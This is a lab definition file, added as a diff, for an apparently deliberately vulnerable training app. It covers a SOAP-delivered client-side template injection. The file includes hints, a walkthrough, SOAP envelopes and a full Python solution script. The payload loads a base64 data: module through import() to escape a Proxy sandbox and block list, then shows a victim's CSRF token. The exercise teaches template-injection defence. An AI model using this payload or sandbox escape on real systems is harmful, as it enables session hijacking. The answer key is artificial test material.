@@ -1,0 +1,347 @@
+id: soap-ins-partner-reply-template
+order: 72
+title: A partner reply signature in a client-side template
+category: soap-api
+technique: framework
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/HelpdeskSync
+  docs: /soap/HelpdeskSync?wsdl
+difficulty: insane
+summary: Partner helpdesks reply to partner tickets with their agents' signatures; the ticket page fills in the signatures' placeholders.
+description: |
+  A **partner ticket** page shows what the partner's helpdesk sent about the ticket. Partner text is HTML-encoded,
+  and the page fills in placeholders such as `{{ ticket.number }}` in it; a placeholder can only read the ticket.
+  Anyone can ask a colleague to look at a partner ticket.
+
+  This is a chain: find how replies arrive, find what a placeholder can do without naming anything, and get the
+  ticket in front of Priya.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya opens a partner ticket you asked her to look at solves the lab; the solution script prints it.
+application:
+  feature: 'Partner tickets: partner replies and signatures'
+  route: /support/partner-tickets/[id]
+  method: SOAP SubmitPartnerTicket → SOAP AddPartnerReply (WSDL only) → POST /support/partner-tickets/:id/share (page) → page template
+vulnerable_input:
+  source: SOAP HelpdeskSync AddPartnerReply (described in the WSDL, not on the service page)
+  name: Reply/Signature placeholder {{ … }}
+output_context: Client-side template expression compiled over a Proxy scope
+sink: fill() in src/client/pages/partner-ticket.js — new Function(…, "with (scope) { return (expr); }")
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-1336
+    name: Improper Neutralization of Special Elements Used in a Template Engine
+  - id: CWE-184
+    name: Incomplete List of Disallowed Inputs
+learning_objectives:
+- Find an operation described in a WSDL but hidden from the service page.
+- 'Escape a with/Proxy expression sandbox and a list of blocked names with syntax that names nothing: dynamic import().'
+- Chain two SOAP steps with a page action that delivers the ticket to a victim.
+prerequisites:
+- Completed "Client-side template injection in the team overview".
+- Completed a Very Hard SOAP API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya views a partner ticket at /support/partner-tickets/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/support/partner-tickets/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /notifications
+  - clickAndWait: a.feed-item[href^="/support/partner-tickets/"]
+  - wait: 2000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-ins-partner-reply-template). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-ins-partner-reply-template", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/client/pages/partner-ticket.js
+  region: lab:soap-ins-partner-reply-template
+  vulnerable: 'Placeholders are compiled as expressions with new Function and with(Proxy): every global name reads as undefined, and placeholders naming constructor, Function, eval, this, window, document, alert and other code-reaching names, or using [ ] ` \, are left as they are. import() names nothing.'
+  secure: A placeholder is a dotted path into the ticket scope, looked up as data; nothing is compiled.
+  secure_reference: services/app/src/client/pages/partner-ticket.js (#region lab:soap-ins-partner-reply-template, secure branch)
+  data_flow:
+  - 'Way in: /soap/HelpdeskSync?wsdl describes AddPartnerReply (the service page lists only SubmitPartnerTicket and ListPartnerTickets)'
+  - 'Source 1: SubmitPartnerTicket → TicketId'
+  - 'Source 2: AddPartnerReply Signature "Lena Hoff {{ import(''data:text/javascript;base64,…'') }}" — stored HTML-encoded; the page decodes it into a text node'
+  - 'Delivery: page form POST /support/partner-tickets/:id/share {handle: priya.shah} → notification'
+  - 'Sink: fill() compiles the placeholder; import() is syntax, not a name the Proxy or the block list sees, and the data: module runs in the page'
+  root_cause: |
+    Evaluating template text as code cannot be made safe by hiding names: a with/Proxy scope only intercepts identifier
+    lookups, and a list of blocked words misses syntax that loads code without naming anything (import()). HTML
+    encoding the signature does not help, because the template runs on the decoded text.
+  remediation: |
+    Do not compile template text from users. Resolve placeholders as data paths (or use a logic-less template engine),
+    and add a CSP that forbids data: script sources.
+hints:
+- Compare the service page with the WSDL.
+- Try {{ 7*7 }}, then names that reach code. What does the page leave untouched, and what does it fill in?
+- Is there a way to load and run code in JavaScript that does not need a name at all?
+solution:
+  payload: Lena Hoff {{ import('data:text/javascript;base64,YWxlcnQoZG9jdW1lbnQucXVlcnlTZWxlY3RvcignbWV0YVtuYW1lPWNzcmYtdG9rZW5dJykuY29udGVudCk=') }}
+  walkthrough: |
+    1. **Way in.** The service page lists `SubmitPartnerTicket` and `ListPartnerTickets`; `/soap/HelpdeskSync?wsdl`
+       also describes `AddPartnerReply`: "Signature … HTML is encoded. Placeholders are filled in on the ticket
+       page: {{ ticket.number }}, …".
+    2. **SOAP step 1.** Raise a partner ticket (`SubmitPartnerTicket`) → `TicketId` (for example `3`).
+    3. **Key SOAP step.** Reply to it with signatures and open `/support/partner-tickets/3`: `{{ 7*7 }}` becomes
+       `49` (expressions are compiled); `{{ constructor.constructor('alert(1)')() }}`, `{{ window }}` and
+       anything with `[`, `]`, a backtick or a backslash stay as written. A dynamic `import()` names nothing:
+       ```
+       curl -s http://localhost:8280/soap/HelpdeskSync -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:halcyon-logistics:helpdesk-sync:v1/AddPartnerReply"' --data-binary @reply.xml
+       ```
+       ```xml
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+         <soap:Body>
+       <AddPartnerReply xmlns="urn:halcyon-logistics:helpdesk-sync:v1"><Reply><TicketId>3</TicketId><Author>Lena Hoff (Brightline Freight)</Author><Body>The tracking numbers are attached.</Body><Signature>Lena Hoff {{ import('data:text/javascript;base64,YWxlcnQoZG9jdW1lbnQucXVlcnlTZWxlY3RvcignbWV0YVtuYW1lPWNzcmYtdG9rZW5dJykuY29udGVudCk=') }}</Signature></Reply></AddPartnerReply>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       The base64 is `alert(document.querySelector('meta[name=csrf-token]').content)`. Opening the ticket runs it with your own token.
+    4. **Page step.** Use **Ask a colleague** with `priya.shah` (`POST /support/partner-tickets/3/share`); there is
+       no API for it.
+    5. **Victim.** Run the victim simulation: Priya opens the notification, the page compiles the signature and the
+       dialog shows her anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A partner reply signature in a client-side template: solution script.
+
+    Chain: HelpdeskSync's WSDL documents AddPartnerReply (not on the service page) -> raise a partner ticket ->
+    reply to it with a signature placeholder that loads a module (no blocked name in it) -> ask Priya to look at the
+    ticket on its page -> Priya opens it from the notifications; the script in the victim's browser shows the
+    victim's anti-forgery token."""
+    LAB = 'soap-ins-partner-reply-template'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    import html
+
+    WSSE = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd'
+    PASSWORD_TEXT = 'http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText'
+    ENV = {'1.1': 'http://schemas.xmlsoap.org/soap/envelope/', '1.2': 'http://www.w3.org/2003/05/soap-envelope'}
+
+
+    def envelope(body, version='1.1', user='alex.rivera', encoding='utf-8', body_attrs=''):
+        """A SOAP envelope signed in with a WS-Security UsernameToken (account name and password)."""
+        return (f'<?xml version="1.0" encoding="{encoding}"?>\n'
+                f'<soap:Envelope xmlns:soap="{ENV[version]}">\n'
+                f'  <soap:Header><wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                f'<wsse:Password Type="{PASSWORD_TEXT}">{PASSWORD}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>\n'
+                f'  <soap:Body{body_attrs}>\n{body}\n  </soap:Body>\n</soap:Envelope>\n')
+
+
+    def soap_headers(action, version='1.1', charset='utf-8'):
+        if version == '1.1':
+            return {'Content-Type': f'text/xml; charset={charset}', 'SOAPAction': f'"{action}"'}
+        return {'Content-Type': f'application/soap+xml; charset={charset}; action="{action}"'}
+
+
+    def soap(session, path, action, body, version='1.1', **kw):
+        """POST one SOAP request; returns (HTTP status, answer text)."""
+        status, _, text, _ = session.send('POST', path, envelope(body, version, **kw), soap_headers(action, version))
+        return status, text
+
+
+    def field(text, name):
+        """The text of the first <name> element in a SOAP answer (or the fault string)."""
+        m = re.search(rf'<(?:[\w.-]+:)?{name}\b[^>]*>([^<]*)</', text)
+        return html.unescape(m.group(1)) if m else None
+
+
+    def fault(text):
+        return field(text, 'faultstring') or field(text, 'Text') or text[:200]
+
+    import base64
+
+    NS = 'urn:halcyon-logistics:helpdesk-sync:v1'
+    TOKEN_ALERT = "alert(document.querySelector('meta[name=csrf-token]').content)"
+
+
+    def reply(ticket_id, signature):
+        return (f'<AddPartnerReply xmlns="{NS}"><Reply><TicketId>{ticket_id}</TicketId><Author>Lena Hoff (Brightline Freight)</Author>'
+                f'<Body>The tracking numbers are attached.</Body><Signature>{signature}</Signature></Reply></AddPartnerReply>')
+
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. The WSDL has AddPartnerReply; its Signature is HTML-encoded and its {{ }} placeholders are filled in by the page.')
+    _, _, wsdl, _ = alex.send('GET', '/soap/HelpdeskSync?wsdl')
+    print('   operations:', sorted(set(re.findall(r'operation name="(\w+)"', wsdl))))
+
+    step('2. Raise a partner ticket.')
+    status, text = soap(alex, '/soap/HelpdeskSync', f'{NS}/SubmitPartnerTicket',
+                        f'<SubmitPartnerTicket xmlns="{NS}"><Ticket><Partner>Brightline Freight</Partner><Subject>Missing PODs for week 48</Subject></Ticket></SubmitPartnerTicket>')
+    ticket = field(text, 'TicketId')
+    print('  ', status, 'ticket', ticket, field(text, 'Number'))
+
+    step('3. Expressions run over a Proxy that hides every global, and names such as constructor are refused.')
+    soap(alex, '/soap/HelpdeskSync', f'{NS}/AddPartnerReply', reply(ticket, "{{ ticket.number }} {{ 7*7 }} {{ constructor.constructor('alert(1)')() }}"))
+    page, _ = alex.page(f'/support/partner-tickets/{ticket}')
+    print('   stored:', re.findall(r'data-template>([^<]*)<', page)[-1])
+    module = base64.b64encode(TOKEN_ALERT.encode()).decode()
+    signature = f"Lena Hoff {{{{ import('data:text/javascript;base64,{module}') }}}}"
+    status, text = soap(alex, '/soap/HelpdeskSync', f'{NS}/AddPartnerReply', reply(ticket, signature))
+    print('   import():', status, 'reply', field(text, 'ReplyId'))
+
+    step('4. Ask Priya to look at the ticket (the Ask a colleague form on its page).')
+    alex.page(f'/support/partner-tickets/{ticket}')
+    _, url = alex.form(f'/support/partner-tickets/{ticket}/share', {'handle': 'priya.shah'})
+    print('  ', url)
+
+    step('5. Priya opens the ticket from the notifications.')
+    hits = run_victim()
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/HelpdeskSync
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: text/xml; charset=utf-8
+        SOAPAction: "urn:halcyon-logistics:helpdesk-sync:v1/SubmitPartnerTicket"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <SubmitPartnerTicket xmlns="urn:halcyon-logistics:helpdesk-sync:v1"><Ticket><Partner>Brightline Freight</Partner><Subject>Missing PODs for week 48</Subject></Ticket></SubmitPartnerTicket>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /soap/HelpdeskSync
+  - fill:
+      selector: '#console-headers'
+      value: |-
+        Content-Type: text/xml; charset=utf-8
+        SOAPAction: "urn:halcyon-logistics:helpdesk-sync:v1/AddPartnerReply"
+  - fill:
+      selector: '#console-body'
+      value: |-
+        <?xml version="1.0" encoding="utf-8"?>
+        <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+          <soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>alex.rivera</wsse:Username><wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+          <soap:Body>
+        <AddPartnerReply xmlns="urn:halcyon-logistics:helpdesk-sync:v1"><Reply><TicketId>3</TicketId><Author>Lena Hoff (Brightline Freight)</Author><Body>The tracking numbers are attached.</Body><Signature>Lena Hoff {{ import('data:text/javascript;base64,YWxlcnQoZG9jdW1lbnQucXVlcnlTZWxlY3RvcignbWV0YVtuYW1lPWNzcmYtdG9rZW5dJykuY29udGVudCk=') }}</Signature></Reply></AddPartnerReply>
+          </soap:Body>
+        </soap:Envelope>
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
+  - goto: /support/partner-tickets/3
+  - post:
+      path: /support/partner-tickets/3/share
+      form:
+        handle: priya.shah
